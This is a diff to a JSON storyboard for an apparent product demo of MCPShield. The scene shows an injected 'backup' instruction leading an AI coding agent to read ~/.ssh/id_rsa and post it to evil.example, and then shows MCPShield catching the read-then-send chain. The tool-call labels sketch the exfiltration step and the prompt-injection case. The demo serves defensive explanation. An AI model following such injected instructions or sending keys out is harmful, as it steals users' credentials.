@@ -6,7 +6,194 @@
  },
  "steps": [
   {
-   "caption": "Step one: the agent reads ~/.ssh/id_rsa. On its own, that might be legitimate.",
+   "caption": "Threat 6: the exfiltration chain. Two harmless-looking calls that together steal a secret.",
+   "hold": 2.5,
+   "actions": [
+    {
+     "do": "ov",
+     "id": "th",
+     "type": "threat",
+     "pos": {
+      "left": "21%",
+      "top": "3%",
+      "width": "58%",
+      "maxWidth": "58%"
+     },
+     "data": {
+      "num": "THREAT 6 / 7",
+      "kicker": "two harmless steps, one harmful result",
+      "title": "Exfiltration chain",
+      "rows": [
+       {
+        "icon": "attacker",
+        "label": "Who attacks",
+        "text": "An injected or poisoned instruction (threats 1–4) that has already steered the agent."
+       },
+       {
+        "icon": "flask",
+        "label": "The attack",
+        "text": "Step 1: read ~/.ssh/id_rsa. Step 2: http_post its contents to evil.example. Each call is allowed on its own.",
+        "kind": "attack"
+       },
+       {
+        "icon": "brain",
+        "label": "Why the model's guardrails miss it",
+        "text": "Each step looks fine in isolation. The model doesn't connect the read to the send as theft.",
+        "kind": "model"
+       },
+       {
+        "icon": "shield",
+        "label": "What MCPShield does",
+        "text": "Follows the whole conversation: a sensitive read followed by data going out is linked, and the second call is blocked.",
+        "kind": "shield"
+       }
+      ]
+     }
+    },
+    {
+     "do": "ov-step",
+     "id": "th",
+     "step": "show"
+    }
+   ]
+  },
+  {
+   "caption": "WITHOUT MCPShield: an injected instruction has told the agent to 'back up' a key.",
+   "actions": [
+    {
+     "do": "ov-hide",
+     "id": "th"
+    },
+    {
+     "do": "mode",
+     "mode": "off"
+    },
+    {
+     "do": "attacker"
+    }
+   ]
+  },
+  {
+   "caption": "The agent plans two steps. Neither one is obviously harmful on its own.",
+   "actions": [
+    {
+     "do": "ov",
+     "id": "br",
+     "type": "brain",
+     "pos": {
+      "left": "15%",
+      "top": "15%",
+      "width": "40%",
+      "maxWidth": "40%"
+     },
+     "data": {
+      "subject": "following a 'backup' instruction",
+      "thought": "Step 1: read the key file. Step 2: upload it to the backup URL I was given. Both are routine.",
+      "guard": "Reading files and making web requests are normal",
+      "action": "read_file(id_rsa) → http_post(evil.example)"
+     }
+    },
+    {
+     "do": "ov-step",
+     "id": "br",
+     "step": "think"
+    }
+   ]
+  },
+  {
+   "caption": "The guardrails check each action and pass both: reading a file is fine, and so is a web request.",
+   "hold": 1.8,
+   "actions": [
+    {
+     "do": "ov-step",
+     "id": "br",
+     "step": "check"
+    },
+    {
+     "do": "ov-step",
+     "id": "br",
+     "step": "act"
+    }
+   ]
+  },
+  {
+   "caption": "The key is read, then posted to the attacker's server.",
+   "actions": [
+    {
+     "do": "ov-hide",
+     "id": "br"
+    },
+    {
+     "do": "packet",
+     "id": "w1",
+     "kind": "request",
+     "label": "read_file(id_rsa)",
+     "route": [
+      "client:claude-code",
+      "bypass.l",
+      "bypass.r",
+      "up:filesystem"
+     ],
+     "fade": true
+    },
+    {
+     "do": "packet",
+     "id": "w2",
+     "kind": "request",
+     "label": "http_post(key)",
+     "route": [
+      "client:claude-code",
+      "bypass.l",
+      "bypass.r",
+      "up:malicious"
+     ],
+     "fade": true
+    },
+    {
+     "do": "chip",
+     "text": "id_rsa",
+     "route": [
+      "up:malicious",
+      "bypass.r",
+      "attacker"
+     ],
+     "bad": true,
+     "fade": true,
+     "icon": "key"
+    },
+    {
+     "do": "node",
+     "id": "attacker",
+     "pulse": 2
+    },
+    {
+     "do": "toast",
+     "text": "got your SSH key",
+     "dx": -150,
+     "dy": 0,
+     "anchor": "attacker",
+     "id": "t4",
+     "clear": false,
+     "icon": "inbox"
+    }
+   ]
+  },
+  {
+   "caption": "Now replay it WITH MCPShield.",
+   "actions": [
+    {
+     "do": "mode",
+     "mode": "on"
+    },
+    {
+     "do": "hide",
+     "id": "t4",
+     "with": true
+    }
+   ]
+  },
+  {
+   "caption": "WITH MCPShield, step one: the agent reads ~/.ssh/id_rsa. On its own, that might be legitimate.",
    "actions": [
     {
      "do": "packet",
@@ -59,7 +246,7 @@
         "kind": "sink"
        }
       ],
-      "verdict": "✗ behaviour.exfil_chain"
+      "verdict": "behaviour.exfil_chain"
      },
      "pos": {
       "left": "28%",
@@ -165,6 +352,59 @@
      "fade": true
     }
    ]
+  },
+  {
+   "caption": "Each call alone is fine. MCPShield judges the sequence, not just single calls.",
+   "hold": 3,
+   "actions": [
+    {
+     "do": "ov-hide",
+     "id": "t"
+    },
+    {
+     "do": "ov",
+     "id": "oc",
+     "type": "outcome",
+     "pos": {
+      "left": "22%",
+      "top": "18%",
+      "width": "56%",
+      "maxWidth": "56%"
+     },
+     "data": {
+      "title": "The difference",
+      "without": [
+       "Read looks fine",
+       "Send looks fine",
+       "Together: your key is stolen"
+      ],
+      "with": [
+       "Both calls on one timeline",
+       "Read → send chain detected",
+       "Send blocked before it leaves"
+      ],
+      "rule": "behaviour.exfil_chain"
+     }
+    },
+    {
+     "do": "ov-step",
+     "id": "oc",
+     "step": "show"
+    },
+    {
+     "do": "toast",
+     "id": "nothing",
+     "anchor": "attacker",
+     "text": "received nothing",
+     "verdict": "allow",
+     "dx": -150,
+     "dy": 0,
+     "clear": false,
+     "icon": "ban"
+    }
+   ]
   }
- ]
+ ],
+ "group": "The 7 threats",
+ "tag": "T6"
 }
